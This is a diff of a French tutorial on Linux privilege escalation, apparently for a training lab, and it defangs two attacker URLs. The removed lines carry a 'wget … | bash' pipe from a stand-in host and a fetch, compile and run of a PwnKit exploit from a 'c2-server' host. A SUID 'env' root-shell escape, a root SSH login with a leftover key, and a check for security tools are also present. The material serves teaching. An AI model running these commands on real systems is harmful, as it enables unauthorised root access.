@@ -21,7 +21,7 @@ Un accès initial par une faille web ou un exploit donne souvent un compte de se
 
 | Faiblesse | Découverte, puis élévation |
 | --- | --- |
-| Système ancien | `uname -a` montre un Ubuntu 16.04 non mis à jour : l'attaquant lance un exploit comme PwnKit, `wget http://bad.thm/pwnkit.sh \| bash`. |
+| Système ancien | `uname -a` montre un Ubuntu 16.04 non mis à jour : l'attaquant lance un exploit comme PwnKit, `wget hxxp[://]bad[.]thm/pwnkit.sh \| bash`. |
 | Binaire SUID | `find /bin -perm 4000` trouve `env` avec le bit SUID : `/bin/env /bin/bash -p` donne un shell root. |
 | Clé oubliée | `ls /etc/ssh` montre un fichier `ssh-backup-key` non protégé : `ssh root@127.0.0.1 -i ssh-backup-key`. |
 
@@ -37,7 +37,7 @@ ps aux | egrep "edr|splunk|elastic"                   # outils de sécurité pr�
 uname -r                                              # vieux noyau 4.4
 
 # 2. Téléchargement dans un dossier temporaire
-wget http://c2-server.thm/pwnkit.c -O /tmp/pwnkit.c
+wget hxxp[://]c2-server[.]thm/pwnkit.c -O /tmp/pwnkit.c
 gcc /tmp/pwnkit.c -o /tmp/pwnkit
 chmod +x /tmp/pwnkit
 /tmp/pwnkit
